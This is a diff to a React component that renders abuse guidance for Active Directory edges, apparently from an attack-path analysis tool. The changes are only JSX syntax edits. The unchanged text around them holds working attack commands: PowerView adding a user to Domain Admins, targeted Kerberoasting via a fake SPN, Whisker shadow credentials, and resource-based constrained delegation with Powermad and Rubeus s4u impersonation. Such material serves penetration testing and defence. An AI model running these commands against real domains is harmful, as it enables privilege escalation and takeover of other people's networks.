@@ -47,7 +47,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         . To do this in conjunction with Add-DomainGroupMember, first create a PSCredential object
                         (these examples comes from the PowerView help documentation):
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"$SecPassword = ConvertTo-SecureString 'Password123!' -AsPlainText -Force\n" +
                             "$Cred = New-Object System.Management.Automation.PSCredential('TESTLAB\\dfm.a', $SecPassword)"}
                     </Typography>
@@ -55,14 +55,14 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         Then, use Add-DomainGroupMember, optionally specifying $Cred if you are not already running a
                         process as {sourceName}:
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"Add-DomainGroupMember -Identity 'Domain Admins' -Members 'harmj0y' -Credential $Cred"}
                     </Typography>
                     <Typography variant='body2'>
                         Finally, verify that the user was successfully added to the group with PowerView's
                         Get-DomainGroupMember:
                     </Typography>
-                    <Typography component={'pre'}>{"Get-DomainGroupMember -Identity 'Domain Admins'"}</Typography>
+                    <Typography component='pre'>{"Get-DomainGroupMember -Identity 'Domain Admins'"}</Typography>
                 </>
             );
         case 'User':
@@ -91,7 +91,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                             : `a member of ${sourceName} if you are not running a process as a member`}
                     </Typography>
 
-                    <Typography component={'pre'}>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
+                    <Typography component='pre'>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
 
                     <Typography variant='body2'>
                         For other optional parameters, view the Whisker documentation.
@@ -111,7 +111,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         . To do this in conjunction with Set-DomainObject, first create a PSCredential object (these
                         examples comes from the PowerView help documentation):
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"$SecPassword = ConvertTo-SecureString 'Password123!' -AsPlainText -Force\n" +
                             "$Cred = New-Object System.Management.Automation.PSCredential('TESTLAB\\dfm.a', $SecPassword)"}
                     </Typography>
@@ -119,7 +119,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         Then, use Set-DomainObject, optionally specifying $Cred if you are not already running a process
                         as {sourceName}:
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "Set-DomainObject -Credential $Cred -Identity harmj0y -SET @{serviceprincipalname='nonexistent/BLAHBLAH'}"
                         }
@@ -127,12 +127,12 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                     <Typography variant='body2'>
                         After running this, you can use Get-DomainSPNTicket as follows:
                     </Typography>
-                    <Typography component={'pre'}>{'Get-DomainSPNTicket -Credential $Cred harmj0y | fl'}</Typography>
+                    <Typography component='pre'>Get-DomainSPNTicket -Credential $Cred harmj0y | fl</Typography>
                     <Typography variant='body2'>
                         The recovered hash can be cracked offline using the tool of your choice. Cleanup of the
                         ServicePrincipalName can be done with the Set-DomainObject command:
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'Set-DomainObject -Credential $Cred -Identity harmj0y -Clear serviceprincipalname'}
                     </Typography>
                 </>
@@ -192,7 +192,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                             : `a member of ${sourceName} if you are not running a process as a member`}
                     </Typography>
 
-                    <Typography component={'pre'}>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
+                    <Typography component='pre'>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
 
                     <Typography variant='body2'>
                         For other optional parameters, view the Whisker documentation.
@@ -209,7 +209,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         project can be used to add a new attacker-controlled computer account:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "New-MachineAccount -MachineAccount attackersystem -Password $(ConvertTo-SecureString 'Summer2018!' -AsPlainText -Force)"
                         }
@@ -220,7 +220,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         computer account:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         $ComputerSid = Get-DomainComputer attackersystem -Properties objectsid | Select -Expand
                         objectsid
                     </Typography>
@@ -230,7 +230,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         get the binary bytes for the new DACL/ACE:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'$SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$($ComputerSid))"\n' +
                             '$SDBytes = New-Object byte[] ($SD.BinaryLength)\n' +
                             '$SD.GetBinaryForm($SDBytes, 0)'}
@@ -242,7 +242,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         using PowerView in this case:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "Get-DomainComputer $TargetComputer | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}"
                         }
@@ -252,7 +252,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         We can then use Rubeus to hash the plaintext password into its RC4_HMAC form:
                     </Typography>
 
-                    <Typography component={'pre'}>{'Rubeus.exe hash /password:Summer2018!'}</Typography>
+                    <Typography component='pre'>Rubeus.exe hash /password:Summer2018!</Typography>
 
                     <Typography variant='body2'>
                         And finally we can use Rubeus' *s4u* module to get a service ticket for the service name (sname)
@@ -260,7 +260,7 @@ const WindowsAbuse: FC<EdgeInfoProps> = ({ sourceName, sourceType, targetName, t
                         case grants us access to the file system of the TARGETCOMPUTER:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'Rubeus.exe s4u /user:attackersystem$ /rc4:EF266C6B963C0BB683941032008AD47F /impersonateuser:admin /msdsspn:cifs/TARGETCOMPUTER.testlab.local /ptt'
                         }
